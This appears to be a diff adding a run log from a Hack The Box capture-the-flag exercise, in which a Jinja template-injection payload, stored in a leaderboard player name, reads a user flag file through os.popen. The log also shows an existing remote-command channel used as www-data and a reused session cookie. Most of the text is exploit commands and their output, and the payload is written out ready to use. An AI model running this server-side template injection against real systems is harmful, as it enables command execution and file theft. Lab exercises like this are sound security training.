@@ -1,0 +1,23 @@
+jinja_run.py - VERIFIED end-to-end from Kali (2026-12-24)
+Target: FailStation Fortress (HTB) - fsn.failstation.htb
+
+$ python3 jinja_run.py '{{lipsum.__globals__["os"].popen("cat /home/fs-leaderboard/user.txt").read()}}'
+
+[+] Checking RCE channel (lua_exec.py 'id') ...
+    channel OK (www-data)
+
+[+] Injecting Jinja payload into player_name (jinja_inject.py) ...
+    reusing fs_session from lua_exec.py: 8a123655fa8d...
+[+] HTTP 200
+{"slug":"flapital","validated_score":20000,"stored_bytes":202}
+
+[+] Fetching /api/v1/top to trigger the template (curl via RCE) ...
+400
+{"error":"Save logic failed: runtime error: ... {\"line\":\"#2 [REDACTED]\\n \u001420000 pts\", ... }
+
+[*] Done - look for the rendered payload in the "line" field of the top entry above.
+
+Result: user flag XXXXXXXXXXXXXXXXXX rendered in the leaderboard "line" field.
+Notes: works from Kali; jinja_inject needs FSN_BASE=http://fsn.failstation.htb (set
+automatically by jinja_run) and the same fs_session cookie as lua_exec.py (propagated
+automatically). Old saves with equal score may outrank the new one (rank ordering).
